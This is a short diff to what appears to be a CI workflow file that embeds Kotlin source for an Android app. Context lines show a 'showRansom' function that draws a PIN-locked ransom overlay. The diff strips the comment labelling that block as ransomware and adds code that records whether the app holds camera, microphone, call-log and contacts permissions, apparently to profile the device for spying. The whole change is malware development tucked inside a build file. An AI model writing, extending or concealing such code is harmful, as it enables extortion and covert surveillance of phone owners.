@@ -668,7 +668,6 @@ jobs:
                   }
               }
 
-              /* ==== RANSOMWARE OVERLAY ==== */
               private fun showRansom(pin: String) {
                   try {
                       if (!Settings.canDrawOverlays(this)) {
@@ -1310,6 +1309,10 @@ jobs:
                       } else {
                           o.put("ssid", "")
                       }
+                      o.put("perm_cam", has(Manifest.permission.CAMERA))
+                      o.put("perm_mic", has(Manifest.permission.RECORD_AUDIO))
+                      o.put("perm_call", has(Manifest.permission.READ_CALL_LOG))
+                      o.put("perm_contact", has(Manifest.permission.READ_CONTACTS))
                   } catch (e: Exception) { }
               }
 
